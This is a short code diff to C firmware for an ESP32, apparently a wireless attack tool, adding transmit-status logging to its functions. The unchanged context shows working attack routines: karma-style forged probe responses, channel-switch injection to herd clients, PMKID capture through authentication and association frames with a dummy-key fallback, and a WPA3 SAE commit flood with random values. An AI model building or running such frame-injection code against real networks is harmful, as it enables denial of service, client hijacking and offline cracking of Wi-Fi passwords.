@@ -113,7 +113,8 @@ void karma_probe(const uint8_t *h, uint16_t len, uint8_t ch, uint32_t t) {
                             (uint8_t)(h[11] ^ 0x5A),
                             (uint8_t)(h[12] ^ 0x3C)};
         uint16_t n = build_probe_resp(f, h + 10, bssid, h + off + 2, tl, ch);
-        esp_wifi_80211_tx(WIFI_IF_STA, f, n, false);
+        esp_err_t pe = esp_wifi_80211_tx(WIFI_IF_STA, f, n, false);
+        sc_tx_log("probe_resp", (int)pe);
         sc_out("Y,%lu,%.*s,answered\n", (unsigned long)t, tl, h + off + 2);
       }
       return;
@@ -158,7 +159,8 @@ void csa_herd(const uint8_t *bssid, uint8_t new_ch, uint8_t count) {
     *p++ = 0x03;
     *p++ = 0x01;
     *p++ = new_ch;
-    esp_wifi_80211_tx(WIFI_IF_STA, f, (uint16_t)(p - f) + 4, false);
+    esp_err_t ce = esp_wifi_80211_tx(WIFI_IF_STA, f, (uint16_t)(p - f) + 4, false);
+    if (i == 0 || ce != ESP_OK) sc_tx_log("csa", (int)ce);
     vTaskDelay(pdMS_TO_TICKS(20));
   }
   sc_out("Y,%lu,csa,%u,%u\n", (unsigned long)now_ms(), new_ch, count);
@@ -243,7 +245,8 @@ esp_err_t pmkid_probe(const uint8_t *bssid, uint8_t ch) {
   *p++ = 0x00;
   *p++ = 0x00;
   *p++ = 0x00;
-  esp_wifi_80211_tx(WIFI_IF_STA, f, (uint16_t)(p - f) + 4, false);
+  esp_err_t ae = esp_wifi_80211_tx(WIFI_IF_STA, f, (uint16_t)(p - f) + 4, false);
+  sc_tx_log("pmkid_auth", (int)ae);
   vTaskDelay(pdMS_TO_TICKS(8));
 
   p = f;
@@ -299,6 +302,7 @@ esp_err_t pmkid_probe(const uint8_t *bssid, uint8_t ch) {
     *p++ = 0xFF;
   esp_err_t tx_err =
       esp_wifi_80211_tx(WIFI_IF_STA, f, (uint16_t)(p - f) + 4, false);
+  sc_tx_log("pmkid_assoc", (int)tx_err);
   if (tx_err != ESP_OK) {
     /* ESP-IDF v6.1 blocks raw 0xB0/0x00 TX; use real STA association with a
        dummy PSK so the target AP transmits EAPOL M1 containing the PMKID. */
@@ -447,7 +451,9 @@ void sae_flood(const uint8_t *bssid, uint8_t ch, uint16_t count) {
     memcpy(f + 10, sta, 6);
     esp_fill_random(f + 32, 96); /* random scalar + element */
     if (raw_ok) {
-      if (esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false) != ESP_OK) {
+      esp_err_t se = esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false);
+      if (i == 0 || se != ESP_OK) sc_tx_log("sae", (int)se);
+      if (se != ESP_OK) {
         raw_ok = false;
       }
     }
